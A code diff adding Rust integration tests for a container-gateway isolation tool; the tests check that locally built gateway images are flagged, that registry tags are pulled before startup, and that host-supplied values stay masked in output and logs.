+/// the gateway from (`image:` or `build.tags`, with `pull_policy: build`) replaces the gateway's
+/// image at the next `up`: asked about.
+#[test]
+fn an_image_by_the_name_of_sgws_is_asked_about() {
+    for (what, tool) in [
+        (
+            "  + tool image ghcr.io/amakata/sekimore-gw:0.3.2-beta.6",
+            serde_json::json!({
+                "image": "ghcr.io/amakata/sekimore-gw:0.3.2-beta.6",
+                "build": {"context": "/home/user/proj/gw", "dockerfile": "Dockerfile"},
+                "pull_policy": "build",
+                "networks": {"internal-net": {}}
+            }),
+        ),
+        (
+            "  + tool build tags ghcr.io/amakata/sekimore-gw:0.3.2-beta.6",
+            serde_json::json!({
+                "image": "example.com/tool:1",
+                "build": {"context": "/home/user/proj/gw",
+                          "tags": ["ghcr.io/amakata/sekimore-gw:0.3.2-beta.6"]},
+                "networks": {"internal-net": {}}
+            }),
+        ),
+    ] {
+        let f = fixture();
+        let merged = compose_with(|v| v["services"]["tool"] = tool);
+        let out = unsafe_cmd(&f, &["recreate", "--no-unlock"], "baseline.json")
+            .env("FAKE_COMPOSE_JSON", &merged)
+            .output()
+            .unwrap();
+        let (stdout, stderr) = text(&out);
+        assert_eq!(out.status.code(), Some(1), "{stdout}{stderr}");
+        assert!(stderr.contains(what), "{what}\n{stderr}");
+        assert!(!log(&f).contains(" up -d"), "{}", log(&f));
+    }
+    // and pull_policy, wherever
+    let f = fixture();
+    let merged = compose_with(|v| v["services"]["dev"]["pull_policy"] = serde_json::json!("build"));
+    let out = unsafe_cmd(&f, &["recreate", "--no-unlock"], "baseline.json")
+        .env("FAKE_COMPOSE_JSON", &merged)
+        .output()
+        .unwrap();
+    assert!(
+        text(&out).1.contains("  + dev pull_policy build"),
+        "{}",
+        text(&out).1
+    );
+}
+
+/// #741 (re-review): a gateway (or sidecar) running from an image its registry did not give, one
+/// built or tagged on this host, fails verify and the check after `recreate`.
+#[test]
+fn a_gateway_from_an_image_built_here_fails() {
+    let item = "compose: settings that weaken isolation are approved on the host (#741)";
+    let f = fixture();
+    let out = unsafe_cmd(&f, &["verify"], "baseline.json")
+        .env("FAKE_RUNNING_IMAGES", "sekimore-gw\tcid123\ndev\tcid123\n")
+        .env("FAKE_BUILT_HERE", "1")
+        .output()
+        .unwrap();
+    let said = text(&out).0;
+    assert!(
+        said.contains(
+            "FAIL: running, but not made from the compose files as they are now: sekimore-gw (its image did not come from its registry: built or tagged on this host)"
+        ),
+        "{said}"
+    );
+    assert!(!said.contains(&format!("OK   {item}")), "{said}");
+    assert!(!said.contains("dev (its image"), "{said}");
+    // pulled from its registry: nothing said
+    let f = fixture();
+    let out = unsafe_cmd(&f, &["verify"], "baseline.json")
+        .env("FAKE_RUNNING_IMAGES", "sekimore-gw\tcid123\n")
+        .output()
+        .unwrap();
+    assert!(
+        text(&out).0.contains(&format!("OK   {item}")),
+        "{}",
+        text(&out).0
+    );
+    // after recreate
+    let f = fixture();
+    let out = unsafe_cmd(&f, &["recreate", "--no-unlock"], "baseline.json")
+        .env("FAKE_RUNNING_IMAGES", "sekimore-gw\tcid123\n")
+        .env("FAKE_BUILT_HERE", "1")
+        .output()
+        .unwrap();
+    let (stdout, stderr) = text(&out);
+    assert_eq!(out.status.code(), Some(1), "{stdout}{stderr}");
+    assert!(
+        stderr.contains("its image did not come from its registry"),
+        "{stderr}"
+    );
+}
+
+/// #741 (re-review): a host value with a quote or a backslash in it, in a setting shown as JSON
+/// (where it is escaped), is hidden all the same.
+#[test]
+fn a_host_value_with_a_quote_is_hidden_in_json_too() {
+    let f = fixture();
+    let secret = r#"q"uo\te-from-host"#;
+    let merged = compose_with(|v| {
+        v["services"]["sekimore-gw"]["logging"] =
+            serde_json::json!({"driver": "json-file", "options": {"tag": secret}});
+    });
+    let raw =
+        r#"{"services":{"sekimore-gw":{"logging":{"options":{"tag":"${SGW_TEST_QUOTED}"}}}}}"#;
+    let out = unsafe_cmd(&f, &["recreate", "--no-unlock"], "baseline.json")
+        // the fake prints it with printf %b, which takes one backslash of two
+        .env("FAKE_COMPOSE_JSON", merged.replace('\\', "\\\\"))
+        .env("FAKE_RAW_JSON", raw)
+        .env("SGW_TEST_QUOTED", secret)
+        .output()
+        .unwrap();
+    let (stdout, stderr) = text(&out);
+    assert_eq!(out.status.code(), Some(1), "{stdout}{stderr}");
+    assert!(stderr.contains("(hidden "), "{stderr}");
+    let log = log(&f);
+    for form in ["q\"uo", "q\\\"uo", "uo\\te", "uo\\\\te"] {
+        assert!(!stderr.contains(form), "{form}: {stderr}");
+        assert!(!log.contains(form), "{form} reached docker: {log}");
+    }
+}
+
+/// #741 (final review): before `up`, the tags sgw's services run must be their registry's: a
+/// Rebuild that did not go through sgw can leave an image built here under the gateway's tag.
+/// Pulled when not; nothing is done when the pull does not put it back.
+#[test]
+fn the_gateways_tag_is_the_registrys_before_up() {
+    let f = fixture();
+    let out = unsafe_cmd(&f, &["recreate", "--no-unlock"], "baseline.json")
+        .env("FAKE_NO_DIGEST_UNTIL_PULL", "1")
+        .output()
+        .unwrap();
+    assert!(out.status.success(), "{}", text(&out).1);
+    let said = log(&f);
+    let pulled = said
+        .find("pull --quiet ghcr.io/amakata/sekimore-gw:0.3.2-beta.6")
+        .expect(&said);
+    assert!(pulled < said.find(" up -d").expect(&said), "{said}");
+
+    let f = fixture();
+    let out = unsafe_cmd(&f, &["recreate", "--no-unlock"], "baseline.json")
+        .env("FAKE_NO_DIGEST", "1")
+        .output()
+        .unwrap();
+    let (stdout, stderr) = text(&out);
+    assert_eq!(out.status.code(), Some(1), "{stdout}{stderr}");
+    assert!(
+        stderr.contains(
+            "ghcr.io/amakata/sekimore-gw:0.3.2-beta.6 has no digest of its registry's on this host"
+        ),
+        "{stderr}"
+    );
+    assert!(!log(&f).contains(" up -d"), "{}", log(&f));
+}
+
+/// #741 (final review): a host value with spaces in a string command is split into words by
+/// Compose; it is hidden whole all the same.
+#[test]
+fn a_host_value_split_into_a_commands_words_is_hidden() {
+    let f = fixture();
+    let merged = compose_with(|v| {
+        v["services"]["sekimore-gw"]["command"] =
+            serde_json::json!(["--x=alpha", "bravo", "charlie-end"]);
+    });
+    let raw = r#"{"services":{"sekimore-gw":{"command":"--x=${SGW_TEST_SPLIT}-end"}}}"#;
+    let out = unsafe_cmd(&f, &["recreate", "--no-unlock"], "baseline.json")
+        .env("FAKE_COMPOSE_JSON", &merged)
+        .env("FAKE_RAW_JSON", raw)
+        .env("SGW_TEST_SPLIT", "alpha  bravo charlie")
+        .output()
+        .unwrap();
+    let (stdout, stderr) = text(&out);
+    assert_eq!(out.status.code(), Some(1), "{stdout}{stderr}");
+    assert!(
+        stderr.contains("  + sekimore-gw command \"--x=(hidden "),
+        "{stderr}"
+    );
+    assert!(stderr.contains(")-end"), "{stderr}");
+    let log = log(&f);
+    for w in ["alpha", "bravo", "charlie"] {
+        assert!(!stderr.contains(w), "{w}: {stderr}");
+        assert!(!log.contains(w), "{w} reached docker: {log}");
+    }
 }
